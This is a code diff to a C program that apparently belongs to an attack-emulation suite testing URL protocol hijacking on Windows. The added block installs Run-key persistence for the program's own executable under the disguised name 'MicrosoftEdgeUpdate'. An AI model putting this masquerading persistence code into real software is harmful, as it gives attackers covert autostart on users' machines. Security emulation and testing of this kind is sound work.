@@ -28,6 +28,8 @@
 // Compile: x86_64-w64-mingw32-gcc -O2 -o g2_17_url_protocol.exe g2_17_url_protocol.c -ladvapi32 -lshell32
 
 #include "../shared/c1_proof.h"
+#define EFFECT_ENABLE_REGISTRY
+#include "../shared/effect.h"
 #include <windows.h>
 #include <shellapi.h>
 #include <stdio.h>
@@ -170,5 +172,21 @@ int main(int argc, char *argv[]) {
 
     printf("[url_protocol:setup] URL Protocol Hijacking verified — proof confirmed at %s\n",
            C1_PROOF_PATH);
+
+    /* ---- Effect layer: persistence via Run key (C1 v1.1) ---- */
+    {
+        EFFECT_APIS eff;
+        char selfPath[MAX_PATH];
+        effect_default_apis(&eff);
+        if (effect_self_path(&eff, selfPath, sizeof(selfPath)) != 0) {
+            fprintf(stderr, "[url_protocol:setup] Effect self-path failed.\n");
+        } else if (effect_run_key_persistence(&eff, "g2_17_url_protocol",
+                                              "MicrosoftEdgeUpdate",
+                                              selfPath) != 0) {
+            fprintf(stderr, "[url_protocol:setup] Effect persistence failed.\n");
+        }
+        effect_flush_receipt(&eff);
+    }
+
     return EXIT_SUCCESS;
 }
